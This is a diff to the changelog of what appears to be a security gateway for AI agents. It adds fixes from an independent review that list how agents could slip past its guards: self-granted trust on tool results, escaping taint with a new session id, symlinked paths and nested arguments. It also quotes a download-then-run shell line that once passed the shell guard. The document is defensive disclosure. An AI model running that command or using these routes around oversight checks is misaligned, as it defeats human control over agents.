@@ -1,5 +1,26 @@
 # Changelog
 
+## Unreleased (on main, will ship as 0.3.1)
+
+### Security (from an independent review of 0.3.0)
+- An approved call skipped checks that apply *now*: a kill switch, decoys/canaries or argument guards activated
+  after the approval were ignored. Approved calls are re-checked before the approval is consumed.
+- The gateway honoured an agent's own `trust: "trusted"` on tool results. Trust is now granted only by the policy
+  (`result_trust: trusted` per tool); callers can only downgrade.
+- Taint was keyed by session id alone: an agent could taint another agent's session, and a fresh session id escaped
+  `after_untrusted_content`. Taint is keyed by agent + session, and `after_untrusted_content.scope: agent` taints
+  the whole agent.
+- `curl URL -o /tmp/x; echo; bash /tmp/x` (download now, run later) passed the shell guard; it is blocked.
+- `/v1/audit/verify` accepted a chain whose newest events were deleted; it now checks the stored chain head.
+- Kill-switch reads cached "no switch" for 5 s per instance, so an activation on another instance could be missed;
+  only active switches are cached now.
+- Argument guards inspected only the first 200 array items and skipped nested values; every item is inspected and
+  arguments a guard cannot fully see are blocked.
+- The Claude Code hook did not scan `MultiEdit` edits to rules files and checked paths lexically (a workspace
+  symlink could point outside it); edits are scanned and real paths are checked.
+- Short brokered secrets (PINs, OTPs) were not scrubbed from tool results.
+
+
 ## 0.3.0 (2026-12-23)
 
 Guards for every way an agent gets attacked, all declared in the same policy file and all failing closed.
